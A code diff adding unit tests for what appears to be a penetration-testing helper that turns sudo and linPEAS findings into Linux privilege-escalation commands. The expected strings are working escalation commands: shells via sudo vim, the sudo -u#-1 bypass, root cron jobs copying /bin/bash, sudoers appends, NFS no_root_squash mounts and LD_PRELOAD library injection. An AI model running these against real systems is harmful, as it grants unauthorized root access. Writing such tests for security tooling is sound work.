@@ -1,6 +1,7 @@
 import { describe, it, expect } from 'vitest';
 import { listAllUnixBinaryProfiles } from '../../data/privescBinaries';
-import { binaryReferenceUrl, buildEscalationSteps } from '../../data/privescNextSteps';
+import { binaryReferenceUrl, buildEscalationSteps, buildSpecialEscalation } from '../../data/privescNextSteps';
+import { resolveUnixBinary } from '../../data/privescBinaries';
 import { buildBinaryReferenceUrl } from '../../data/privescBinaries';
 import { parsePrivEscArtifact } from '../../utils/privescParser';
 import { SAMPLE_LINPEAS_ANSI } from '../../components/automation/privescSamples';
@@ -72,5 +73,61 @@ describe('privesc next steps', () => {
     expect(f.commands.some((c) => c.kind === 'fix')).toBe(true);
     expect(buildBinaryReferenceUrl('vim', 'sudo')).toBe(binaryReferenceUrl('vim', 'sudo'));
     expect(binaryReferenceUrl('vim', 'sudo')).toMatch(/#sudo$/);
+  });
+
+  describe('review fixes', () => {
+    const vim = resolveUnixBinary('vim');
+
+    it('puts wildcard flags inside a mid-pattern * so the suffix still matches', () => {
+      const cards = buildEscalationSteps(vim, '/usr/bin/vim', 'sudo', { sudoArgs: '/var/log/app/*.log', hasNoPasswd: true });
+      expect(cards[0].howItWorks).toMatch(/real file/);
+      expect(cards[1].command).toBe("sudo /usr/bin/vim /var/log/app/x -c ':!/bin/sh' /var/log/app/y.log");
+    });
+
+    it('appends wildcard flags when the pattern ends in *', () => {
+      const cards = buildEscalationSteps(vim, '/usr/bin/vim', 'sudo', { sudoArgs: '/opt/notes/*', hasNoPasswd: true });
+      expect(cards[1].command).toBe("sudo /usr/bin/vim /opt/notes/x -c ':!/bin/sh'");
+    });
+
+    it('uses -u#-1 for (ALL, !root)', () => {
+      const cards = buildEscalationSteps(vim, '/usr/bin/vim', 'sudo', { runAs: 'ALL, !root', hasNoPasswd: true });
+      expect(cards[0].command).toBe("sudo -u#-1 /usr/bin/vim -c ':!/bin/sh'");
+      expect(cards[0].howItWorks).toMatch(/1\.8\.28/);
+    });
+
+    it('writes a valid crontab line for /etc/crontab and /etc/cron.d', () => {
+      for (const filePath of ['/etc/crontab', '/etc/cron.d/backup']) {
+        const [c] = buildSpecialEscalation('writable-cron', { filePath });
+        expect(c.command).toContain("'* * * * * root cp /bin/bash");
+      }
+      const [script] = buildSpecialEscalation('writable-cron', { filePath: '/opt/backup.sh' });
+      expect(script.command.startsWith("echo 'cp /bin/bash")).toBe(true);
+    });
+
+    it('targets the actual sudoers file', () => {
+      const [c] = buildSpecialEscalation('writable-sudoers', { filePath: '/etc/sudoers.d/ops' });
+      expect(c.command).toContain('>> /etc/sudoers.d/ops');
+    });
+
+    it('splits the NFS steps so nothing is commented out', () => {
+      const cards = buildSpecialEscalation('nfs-no-root-squash');
+      expect(cards).toHaveLength(2);
+      expect(cards[0].command).not.toContain('#');
+      expect(cards[0].command).toContain('mount -t nfs');
+    });
+
+    it('uses setuid, not setresuid, in the LD_LIBRARY_PATH library', () => {
+      const [c] = buildSpecialEscalation('ld-library-path', { allowedCommand: '/usr/bin/find' });
+      expect(c.command).not.toContain('setresuid');
+    });
+
+    it('keeps the allowed command arguments in the LD_PRELOAD step', () => {
+      const parsed = parsePrivEscArtifact(
+        'Matching Defaults entries for dev on box:\n    env_reset, env_keep+=LD_PRELOAD\nUser dev may run the following commands on box:\n    (root) NOPASSWD: /usr/bin/less /var/log/app.log\n'
+      );
+      const ld = parsed!.findings.find((f) => /LD_PRELOAD/.test(f.title));
+      expect(ld).toBeDefined();
+      expect(ld!.commands[0].command).toContain('sudo LD_PRELOAD=/tmp/zb.so /usr/bin/less /var/log/app.log');
+    });
   });
 });
